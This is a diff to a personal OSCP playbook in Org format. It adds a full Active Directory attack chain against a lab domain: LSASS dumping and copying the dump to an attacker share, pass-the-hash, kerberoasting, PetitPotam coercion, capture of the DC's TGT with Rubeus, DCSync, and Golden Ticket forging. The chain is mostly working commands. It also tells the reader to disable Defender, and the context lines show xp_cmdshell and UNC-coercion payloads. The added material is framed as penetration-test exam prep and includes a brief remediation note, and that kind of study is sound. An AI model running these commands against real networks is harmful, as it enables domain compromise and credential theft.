@@ -1,7 +1,7 @@
 #+TITLE: OSCP Playbook — By Phase & Objective
 #+AUTHOR: vincenzo113
 #+DATE: 2026-12-25
-#+OPTIONS: toc:3 num:t ^:nil
+#+OPTIONS: toc:2 num:1 ^:nil
 #+STARTUP: showall
 
 # Distilled from my own writeups. Everything here is something a box in this
@@ -646,6 +646,141 @@ EXEC master..xp_cmdshell 'whoami';
 EXEC xp_dirtree '\\$lhost\share';
 #+end_src
 
+** Objective: unconstrained delegation → Domain Admin (worked chain)
+#+begin_note
+*End-to-end chain (lab bigbank.local, DC=192.168.72.5, PC-CLIENT1=192.168.72.3).*
+A Linux web foothold leaks SMB creds; the password is reused as a *local* admin
+on a Windows workstation; LSASS there yields the *machine-account* hash; that
+machine account enumerates the domain and turns out to hold *unconstrained
+delegation*; coercing the DC to authenticate to that machine captures DC$'s TGT
+→ DCSync → whole domain. Ties together Phase 3/4/6/7.
+#+end_note
+
+*** Foothold → reused SMB creds
+=www-data= shell on a Linux host. =root='s shell history leaks SMB creds
+(=user:password=) — valid in the environment but NOT a domain account and not a
+local login there. A looted secret is a handle; find where it *is* valid next.
+
+*** Lateral: the password is a LOCAL admin on a Windows workstation
+#+begin_src sh
+nxc smb <ip> -u user -p 'password' --local-auth    # [+] (not Pwn3d!)
+#+end_src
+The account is a local admin but its network token is UAC-filtered, so nxc shows
+=[+]=, not =Pwn3d!=. Get in interactively over RDP, then elevate with "Run as
+administrator" to obtain a high-integrity token.
+#+begin_note
+*[+] vs Pwn3d!* =Pwn3d!= = a high-integrity admin token usable *remotely*
+(ADMIN$ access). Local accounts other than the RID-500 Administrator hit *Remote
+UAC token filtering* on the network logon → =[+]= (creds valid) but never
+=Pwn3d!=. Domain accounts and the RID-500 Administrator are not filtered.
+#+end_note
+
+*** Machine-account hash from LSASS
+From the high-integrity session on PC-CLIENT1, dump LSASS (Task Manager →
+=lsass.exe= → "Create dump file", or =procdump=). Exfil the =.DMP= to Kali over
+SMB and parse it with pypykatz → the NT hash of the machine account
+=PC-CLIENT1$=.
+#+begin_src sh
+# Kali: stand up a share to receive the dump
+impacket-smbserver share /tmp/loot -smb2support -user kali -password kali
+#+end_src
+#+begin_src powershell
+# Windows: push the dump to the Kali share
+net use \\<kali>\share /user:kali kali
+copy lsass.DMP \\<kali>\share\
+#+end_src
+#+begin_src sh
+pypykatz lsa minidump lsass.DMP          # → PC-CLIENT1$ NT hash
+#+end_src
+#+begin_note
+*A machine account (HOSTNAME$) is a valid domain principal.* A joined host has a
+randomly generated password, rotated ~every 30 days, kept in LSA secrets as
+=$MACHINE.ACC=. Like any Authenticated User it can *read* AD → it unlocks
+enumeration, kerberoast and BloodHound *even when anonymous/null is denied*.
+#+end_note
+
+*** Domain enum with the machine hash (pass-the-hash)
+#+begin_src sh
+nxc smb  <DC> -u 'PC-CLIENT1$' -H ':<NThash>' --users
+nxc ldap <DC> -u 'PC-CLIENT1$' -H ':<NThash>' --bloodhound -c all --dns-server <DC>
+
+# roast everything into ONE file, crack in a single pass
+GetUserSPNs.py bigbank.local/'PC-CLIENT1$' -hashes ':<NThash>' -dc-ip <DC> \
+  -request -outputfile roast.txt
+GetNPUsers.py  bigbank.local/ -hashes ':<NThash>' -usersfile users.txt \
+  -outputfile roast.txt
+hashcat -m 13100 roast.txt rockyou.txt   # TGS; -m 18200 for the AS-REP lines
+#+end_src
+#+begin_note
+Save every TGS/AS-REP blob with =-outputfile= and crack once — hashcat tests all
+hashes in parallel, so N hashes cost the same wall-clock as one.
+#+end_note
+
+*** The decisive finding: unconstrained delegation
+#+begin_src sh
+impacket-findDelegation bigbank.local/'PC-CLIENT1$' -hashes ':<NThash>' -dc-ip <DC>
+# → PC-CLIENT1$  Unconstrained   (and you already control that machine)
+#+end_src
+#+begin_note
+*Unconstrained delegation.* When a principal Kerberos-authenticates to a service
+on an unconstrained host, it forwards a copy of its *own TGT*, which the host
+caches in LSASS. A TGT = the full keys of that account. So *coerce the DC* to
+authenticate to an unconstrained machine you control → you capture *DC$'s TGT*.
+Contrast constrained delegation: there you only receive limited service tickets
+to specific SPNs, never the full TGT — accounts that delegate only to other
+workstations are low-value for DA.
+#+end_note
+
+*** Coerce the DC → capture its TGT
+#+begin_note
+*PetitPotam is NOT bundled in Impacket* — it's a standalone tool
+(=topotam/PetitPotam=, abuses MS-EFSR). The original 2021 bug was unauthenticated
+but Microsoft patched anonymous access; it now needs an *authenticated* session —
+any domain account works, e.g. =PC-CLIENT1$='s hash. Coercion alternatives:
+=Coercer= (tries every protocol), =printerbug.py= (MS-RPRN, from
+=dirkjanm/krbrelayx=).
+#+end_note
+1. *On PC-CLIENT1 first*, start the TGT listener:
+   #+begin_src text
+   Rubeus.exe monitor /interval:5 /nowrap
+   #+end_src
+   Defender flags =Rubeus.exe= on disk — in lab =Set-MpPreference
+   -DisableRealtimeMonitoring $true=, or run =krbrelayx= from Kali and never touch
+   the target.
+2. From Kali, coerce the DC *by HOSTNAME, not IP* — an IP target makes auth fall
+   back to NTLM and the TGT is *not* forwarded:
+   #+begin_src sh
+   python3 PetitPotam.py -u 'PC-CLIENT1$' -hashes ':<NThash>' -d bigbank.local \
+     PC-CLIENT1.bigbank.local <DC_IP>
+   #+end_src
+3. Rubeus captures DC$'s TGT (a base64 =doIF...= blob).
+
+*** Use DC$'s TGT → DCSync → own the domain
+#+begin_src sh
+echo "<base64>" | base64 -d > dc.kirbi
+impacket-ticketConverter dc.kirbi dc.ccache
+export KRB5CCNAME=$PWD/dc.ccache
+echo "<DC_IP> dc.bigbank.local bigbank.local" | sudo tee -a /etc/hosts
+impacket-secretsdump -k -no-pass -just-dc bigbank.local/'DC$'@dc.bigbank.local
+#+end_src
+#+begin_note
+=--shares=-style errors as =DC$= (=Broken pipe= / =STATUS_USER_SESSION_DELETED=)
+are harmless — they do NOT mean the auth failed.
+#+end_note
+Result: a full domain dump — NT hashes and Kerberos keys for Administrator,
+=krbtgt= and every account. Post-exploitation:
+#+begin_src sh
+impacket-psexec -hashes :<NT_Administrator> Administrator@<DC>   # SYSTEM on the DC
+# (or impacket-wmiexec). Golden Ticket from the krbtgt key:
+impacket-ticketer -aesKey <krbtgt_aes> -domain-sid <SID> -domain bigbank.local Administrator
+#+end_src
+#+begin_note
+*Remediation.* Disable unconstrained delegation where it isn't needed (prefer
+constrained / RBCD); protect sensitive accounts with "Account is sensitive and
+cannot be delegated" and/or Protected Users; harden against coercion (RPC
+filters, EPA + SMB signing); rotate =krbtgt= *twice* after any compromise.
+#+end_note
+
 * Appendix A — Payloads, delivery & AV evasion
 ** Custom Go reverse shell (beats signatured payloads under Defender)
 #+begin_src go
@@ -770,6 +905,12 @@ list — most lab passwords are a dictionary word + trivial mangle, which lives 
 - *Shell-quote looted creds* — =$=, =*=, =!= get mangled unqualified.
 - *Backup Operators* — you don't need =SeBackupPrivilege= enabled in the token;
   =reg.py= does it server-side.
+- *Coercion by IP falls back to NTLM* → the TGT is never forwarded to your
+  unconstrained host. Always coerce with the target's *FQDN* (PetitPotam/Coercer).
+- *secretsdump as =DC$=* → =--shares=-style =Broken pipe= / =STATUS_USER_SESSION_DELETED=
+  errors are harmless, not an auth failure.
+- *PetitPotam needs auth now* → the 2021 unauth path is patched; feed it any
+  domain account (a machine-account hash is enough).
 
 * Appendix D — Tool index — which tool, and when to reach for it
 Every tool used across these boxes, grouped by the moment you need it.
@@ -799,6 +940,10 @@ Every tool used across these boxes, grouped by the moment you need it.
 | =certipy-ad=                | find & abuse AD CS (ESC1/3/7); auth the pfx (PKINIT or =-ldap-shell=)     |
 | =certipy ca/forge=          | CA host owned → steal CA key (=ca -backup=) and =forge= a DA cert (Golden)|
 | =dacledit.py=               | write an ACE — e.g. grant yourself DCSync with WriteDacl on the domain   |
+| =findDelegation=            | spot unconstrained/constrained delegation (impacket) — the DA shortcut   |
+| =PetitPotam= / =Coercer=    | coerce a DC/host to authenticate to you (standalone; use the FQDN, auth'd)|
+| =printerbug.py=             | MS-RPRN coercion alternative (dirkjanm/krbrelayx)                        |
+| =Rubeus= / =krbrelayx=      | monitor/capture a forwarded TGT on an unconstrained host (Kali-side too) |
 
 ** Kerberos, cracking & credential access
 | Tool                   | Reach for it when...                                                          |
@@ -819,6 +964,9 @@ Every tool used across these boxes, grouped by the moment you need it.
 | =responder=            | capture NetNTLMv2 from coerced auth (=-I tun0=)                               |
 | =ntlm_theft=           | generate the coercion files (.lnk/.scf/...) to drop or upload                 |
 | =ntlmrelayx.py=        | relay coerced NTLMv2 to a signing-off host; dump its SAM/LSA if local admin   |
+| =pypykatz=             | parse an offline LSASS =.DMP= → logged-on creds + machine-account NT hash      |
+| =ticketConverter=      | convert a captured =.kirbi= TGT to a =.ccache= for =KRB5CCNAME=                 |
+| =ticketer=             | forge a Golden Ticket from the =krbtgt= key (=-aesKey=, =-domain-sid=)          |
 
 ** Access, lateral movement & pivoting
 | Tool               | Reach for it when...                                                              |
